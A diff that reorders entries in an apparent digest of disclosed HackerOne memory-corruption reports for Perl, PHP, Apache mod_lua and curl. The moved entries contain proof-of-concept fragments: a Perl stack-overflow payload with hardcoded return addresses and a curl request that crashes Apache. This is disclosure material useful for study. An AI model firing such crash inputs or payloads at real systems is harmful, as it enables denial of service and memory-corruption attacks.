@@ -234,31 +234,6 @@ Source: `hackerone/reports/2021/1084342.md` (https://hackerone.com/reports/10843
     MISC:https://python-security.readthedocs.io/vuln/ctypes-buffer-overflow-pycarg_repr.html
 ```
 
-## #272497 Perl $ENV Key Stack Buffer Overflow — ibb — $1,500 — Stack Overflow
-Source: `hackerone/reports/2019/272497.md` (https://hackerone.com/reports/272497)
-
-```
-    char szBuffer[1024];
-    LPSTR *lpPtr;
-    int index, length = strlen(lpStr)+1;
-```
-
-```
-    for(index = 0; lpStr[index] != '\0' && lpStr[index] != '='; ++index)
-    szBuffer[index] = lpStr[index];
-```
-
-```
-    "\x41\x41\x41\x41" .
-    "\x78\x6e\x3b\x6e" .    # perl526!exit (6E3B6E78)
-    "\x43\x43\x43\x43" .
-    "\x4e\x1d\x1e\x03" .    # exit code (52305230)
-    "\x45\x45\x45\x45" . 
-    "\x46\x46\x46\x46" . 
-    "\x47\x47\x47\x47" . 
-    "\x30\x2c\x3a\x6e";     # perl526!win32_getpid (6e3a2c30)
-```
-
 ## #478368 imagecolormatch Out Of Bounds Write on Heap  — ibb — $1,500 — Memory Corruption - Generic
 Source: `hackerone/reports/2020/478368.md` (https://hackerone.com/reports/478368)
 
@@ -288,6 +263,31 @@ $img2 = imagecreate(0xfff, 0xfff);
 imagecolorallocate($img2, 0, 0, 0);
 imagesetpixel($img2, 0, 0, 255);
 imagecolormatch($img1, $img2);
+```
+
+## #272497 Perl $ENV Key Stack Buffer Overflow — ibb — $1,500 — Stack Overflow
+Source: `hackerone/reports/2019/272497.md` (https://hackerone.com/reports/272497)
+
+```
+    char szBuffer[1024];
+    LPSTR *lpPtr;
+    int index, length = strlen(lpStr)+1;
+```
+
+```
+    for(index = 0; lpStr[index] != '\0' && lpStr[index] != '='; ++index)
+    szBuffer[index] = lpStr[index];
+```
+
+```
+    "\x41\x41\x41\x41" .
+    "\x78\x6e\x3b\x6e" .    # perl526!exit (6E3B6E78)
+    "\x43\x43\x43\x43" .
+    "\x4e\x1d\x1e\x03" .    # exit code (52305230)
+    "\x45\x45\x45\x45" . 
+    "\x46\x46\x46\x46" . 
+    "\x47\x47\x47\x47" . 
+    "\x30\x2c\x3a\x6e";     # perl526!win32_getpid (6e3a2c30)
 ```
 
 ## #476179 Buffer over-write in finfo_open with malformed magic file. — ibb — $1,500 — Heap Overflow
@@ -375,6 +375,26 @@ Source: `hackerone/reports/2019/633607.md` (https://hackerone.com/reports/633607
 ==27051==  Address 0x4da9370 is 176 bytes inside an unallocated block of size 2,796,832 in arena "client"
 ```
 
+## #110352 Perl 5.22 VDir::MapPathA/W Out-of-bounds Reads and Buffer Over-reads — ibb — $1,000 — Memory Corruption - Generic
+Source: `hackerone/reports/2016/110352.md` (https://hackerone.com/reports/110352)
+
+```
+    inline int DriveIndex(char chr)
+    {
+```
+
+```
+     * possiblities -- relative path or absolute path with or without drive letter
+     * OR UNC name
+     */
+    [...]
+```
+
+```
+    inline const char *GetDirA(int index)
+    {
+```
+
 ## #170138 SEH buffer overflow msgfmt_format_message — ibb — $1,000 — Memory Corruption - Generic
 Source: `hackerone/reports/2019/170138.md` (https://hackerone.com/reports/170138)
 
@@ -423,26 +443,6 @@ $v3 = [];
 
 MessageFormatter::formatMessage($v1, $v2, $v3);
 // msgfmt_format_message($v1, $v2, $v3);
-```
-
-## #110352 Perl 5.22 VDir::MapPathA/W Out-of-bounds Reads and Buffer Over-reads — ibb — $1,000 — Memory Corruption - Generic
-Source: `hackerone/reports/2016/110352.md` (https://hackerone.com/reports/110352)
-
-```
-    inline int DriveIndex(char chr)
-    {
-```
-
-```
-     * possiblities -- relative path or absolute path with or without drive letter
-     * OR UNC name
-     */
-    [...]
-```
-
-```
-    inline const char *GetDirA(int index)
-    {
 ```
 
 ## #295380 heap-buffer-overflow in OP_R_BREAK — shopify-scripts — $800 — Heap Overflow
@@ -1280,33 +1280,6 @@ strncpy(keyval, randstr, sizeof(keyval) - 1);
 keyval[sizeof(keyval) - 1] = '\0';  // Null-terminate the string
 ```
 
-## #1434056 Buffer overflow in req_parsebody method in lua_request.c — ibb — - — Heap Overflow
-Source: `hackerone/reports/2022/1434056.md` (https://hackerone.com/reports/1434056)
-
-```
-  ...
-  size_t  vlen = 0;
-  ...
-  ...
-  vlen = end - crlf - 8;
-  buffer = (char *) apr_pcalloc(r->pool, vlen+1);
-  memcpy(buffer, crlf + 4, vlen);
-  ...
-```
-
-```
-   LoadModule lua_module modules/mod_lua.so
-   <Files "*.lua">
-    SetHandler lua-script
-   </Files>
- 
-```
-
-```
-    `curl -v -X POST -H 'content-type: multipart/form-data; boundary=-' --data-binary $'-\r\n\r\naaa-' http://127.0.0.1/test.lua`
-    Apache web server will crash.
-```
-
 ## #3575245 Integer Overflow in curl_multi_get_handles() Leading to Heap Buffer Overflow — curl — - — Classic Buffer Overflow
 Source: `hackerone/reports/2026/3575245.md` (https://hackerone.com/reports/3575245)
 
@@ -1458,6 +1431,33 @@ static char *sanitize_cookie_path(const char *cookie_path)
 
   return Curl_memdup0(cookie_path, len);
 }
+```
+
+## #1434056 Buffer overflow in req_parsebody method in lua_request.c — ibb — - — Heap Overflow
+Source: `hackerone/reports/2022/1434056.md` (https://hackerone.com/reports/1434056)
+
+```
+  ...
+  size_t  vlen = 0;
+  ...
+  ...
+  vlen = end - crlf - 8;
+  buffer = (char *) apr_pcalloc(r->pool, vlen+1);
+  memcpy(buffer, crlf + 4, vlen);
+  ...
+```
+
+```
+   LoadModule lua_module modules/mod_lua.so
+   <Files "*.lua">
+    SetHandler lua-script
+   </Files>
+ 
+```
+
+```
+    `curl -v -X POST -H 'content-type: multipart/form-data; boundary=-' --data-binary $'-\r\n\r\naaa-' http://127.0.0.1/test.lua`
+    Apache web server will crash.
 ```
 
 ## #3738654  Firecracker Out-of-bounds Read/Write Local Privilege Escalation Vulnerability — aws_vdp — - — Out-of-bounds Read
